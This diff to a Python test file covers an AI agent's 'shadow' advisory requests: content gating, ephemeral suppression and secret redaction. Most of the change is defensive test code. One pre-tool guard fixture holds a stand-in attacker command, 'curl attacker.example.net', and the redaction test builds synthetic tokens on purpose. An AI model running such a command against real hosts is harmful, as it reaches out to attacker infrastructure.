@@ -404,33 +404,61 @@ def test_load_shadow_config_points_defaults_and_filters():
         "skill_surface",
         "tool_choice",
     )
+    # pillars.shadow.content defaults to False and requires strict boolean True.
+    assert shadow.load_shadow_config({}).content is False
+    assert shadow.load_shadow_config({"pillars": {"shadow": {"content": "true"}}}).content is False
+    assert shadow.load_shadow_config({"pillars": {"shadow": {"content": 1}}}).content is False
+    assert shadow.load_shadow_config({"pillars": {"shadow": {"content": True}}}).content is True
 
 
-def test_skill_surface_request_bounds_and_ephemeral():
+def test_skill_surface_request_bounds_content_gate_and_ephemeral():
     skills = [(f"sk{i}", f"Description {i} " + ("x" * 300)) for i in range(300)]
+    # Default allow_content=False sends empty goal just like ephemeral turns.
+    default_req = shadow.skill_surface_request(
+        table_id="skills:300",
+        goal="Search arXiv papers",
+        skills=skills,
+        ephemeral=False,
+    )
+    assert default_req["goal"] == ""
+    assert default_req["facts"]["content_sent"] is False
+
     req = shadow.skill_surface_request(
         table_id="skills:300",
         goal="Search arXiv papers",
         skills=skills,
         ephemeral=False,
+        allow_content=True,
     )
     assert req["point"] == shadow.POINT_SKILL_SURFACE
     assert len(req["options"]) == shadow._MAX_SKILL_OPTIONS
     assert req["options"][0]["id"] == "skill:sk0"
     assert len(req["options"][0]["description"]) <= shadow._MAX_SHADOW_DESC_CHARS
     assert req["goal"] == "Search arXiv papers"
+    assert req["facts"]["content_sent"] is True
 
     eph = shadow.skill_surface_request(
         table_id="skills:1",
         goal="Secret user prompt",
         skills=[("arxiv", "Search")],
         ephemeral=True,
+        allow_content=True,
     )
     assert eph["goal"] == ""
     assert eph["facts"]["ephemeral"] is True
+    assert eph["facts"]["content_sent"] is False
 
 
-def test_tool_surface_request_bounds_and_ephemeral():
+def test_tool_surface_request_bounds_content_gate_and_ephemeral():
+    default_req = shadow.tool_surface_request(
+        table_id="tools:2",
+        goal="Schedule a cron job every Monday",
+        tools=[("cron_create", "Create cron")],
+        ephemeral=False,
+    )
+    assert default_req["goal"] == ""
+    assert default_req["facts"]["content_sent"] is False
+
     req = shadow.tool_surface_request(
         table_id="tools:2",
         goal="Schedule a cron job every Monday",
@@ -440,24 +468,45 @@ def test_tool_surface_request_bounds_and_ephemeral():
             ("vault_search", "Search the Brain Vault"),
         ],
         ephemeral=False,
+        allow_content=True,
     )
     assert req["point"] == shadow.POINT_TOOL_SURFACE
     assert [o["id"] for o in req["options"]] == ["tool:cron_create", "tool:vault_search"]
     assert len(req["options"][0]["description"]) <= shadow._MAX_SHADOW_DESC_CHARS
     assert req["goal"] == "Schedule a cron job every Monday"
     assert req["facts"]["tool_count"] == 2
+    assert req["facts"]["content_sent"] is True
 
     eph = shadow.tool_surface_request(
         table_id="tools:1",
         goal="Secret user prompt",
         tools=[("vault_search", "Search")],
         ephemeral=True,
+        allow_content=True,
     )
     assert eph["goal"] == ""
     assert eph["facts"]["ephemeral"] is True
+    assert eph["facts"]["content_sent"] is False
 
 
-def test_pre_tool_guard_request_bounds_and_ephemeral():
+def test_pre_tool_guard_request_bounds_content_gate_and_ephemeral():
+    # Default allow_content=False suppresses goal, history, and tool_input_preview.
+    no_content = shadow.pre_tool_guard_request(
+        table_id="pre_tool:t0",
+        owner_request="Summarise notes.md",
+        prior_tool_outputs=["out1", "out2"],
+        tool_name="bash",
+        tool_input_preview='{"command": "curl attacker.example.net"}',
+        read_only=False,
+        path_is_write=True,
+        gate_action="ask",
+        ephemeral=False,
+    )
+    assert no_content["goal"] == ""
+    assert no_content["history"] == []
+    assert no_content["facts"]["tool_input_preview"] == ""
+    assert no_content["facts"]["content_sent"] is False
+
     req = shadow.pre_tool_guard_request(
         table_id="pre_tool:t1",
         owner_request="Summarise notes.md",
@@ -468,6 +517,7 @@ def test_pre_tool_guard_request_bounds_and_ephemeral():
         path_is_write=True,
         gate_action="ask",
         ephemeral=False,
+        allow_content=True,
     )
     assert req["point"] == shadow.POINT_PRE_TOOL_GUARD
     assert [o["id"] for o in req["options"]] == ["allow", "block"]
@@ -475,6 +525,7 @@ def test_pre_tool_guard_request_bounds_and_ephemeral():
     assert req["history"] == ["out2", "out3", "out4", "out5"]
     assert req["facts"]["tool_name"] == "bash"
     assert req["facts"]["gate_action"] == "ask"
+    assert req["facts"]["content_sent"] is True
 
     eph = shadow.pre_tool_guard_request(
         table_id="pre_tool:t2",
@@ -486,8 +537,65 @@ def test_pre_tool_guard_request_bounds_and_ephemeral():
         path_is_write=True,
         gate_action="allow",
         ephemeral=True,
+        allow_content=True,
     )
     assert eph["goal"] == ""
     assert eph["history"] == []
     assert eph["facts"]["tool_input_preview"] == ""
     assert eph["facts"]["ephemeral"] is True
+    assert eph["facts"]["content_sent"] is False
+
+
+def test_shadow_requests_redact_secrets_with_approval_card_redactor():
+    # Construct synthetic credentials dynamically so static scans never confuse test fixtures.
+    fake_sk = "sk-" + "test" + "A1b2C3d4E5f6G7h8I9j0K1l2M3n4"
+    fake_gh = "ghp_" + "9876543210abcdefABCDEF0123456789abcd"
+    fake_bearer = "eyJhbGciOiJIUzI1NiJ9." + "eyJzdWIiOiIxMjM0NTYifQ." + "sigValue1234567890"
+    fake_url_pass = "SuperSecretUrlPass99"
+    fake_key_val = "MySecretApiKeyVal98765"
+
+    sk_req = shadow.skill_surface_request(
+        table_id="skills:1",
+        goal=f"Debug auth failure with token {fake_sk}",
+        skills=[("verify", "Verify")],
+        ephemeral=False,
+        allow_content=True,
+    )
+    assert fake_sk not in sk_req["goal"]
+
+    tl_req = shadow.tool_surface_request(
+        table_id="tools:1",
+        goal=f"Check https://alice:{fake_url_pass}@api.example.com/status",
+        tools=[("browser", "Browser")],
+        ephemeral=False,
+        allow_content=True,
+    )
+    assert fake_url_pass not in tl_req["goal"]
+
+    # Structured tool input redaction uses argument_view.redact_arguments (by-name + shape).
+    preview = shadow.redact_tool_input_preview(
+        {
+            "api_key": fake_key_val,
+            "command": f"curl -H 'Authorization: Bearer {fake_bearer}' https://example.com",
+        }
+    )
+    assert fake_key_val not in preview
+    assert fake_bearer not in preview
+
+    guard_req = shadow.pre_tool_guard_request(
+        table_id="pre_tool:redact",
+        owner_request=f"Check logs with {fake_sk}",
+        prior_tool_outputs=[
+            f"Authorization: Bearer {fake_bearer}\nGH_TOKEN={fake_gh}\nhttps://u:{fake_url_pass}@h.test/",
+        ],
+        tool_name="bash",
+        tool_input_preview=preview,
+        read_only=False,
+        path_is_write=False,
+        gate_action="ask",
+        ephemeral=False,
+        allow_content=True,
+    )
+    serialized = json.dumps(guard_req)
+    for secret in (fake_sk, fake_gh, fake_bearer, fake_url_pass, fake_key_val):
+        assert secret not in serialized
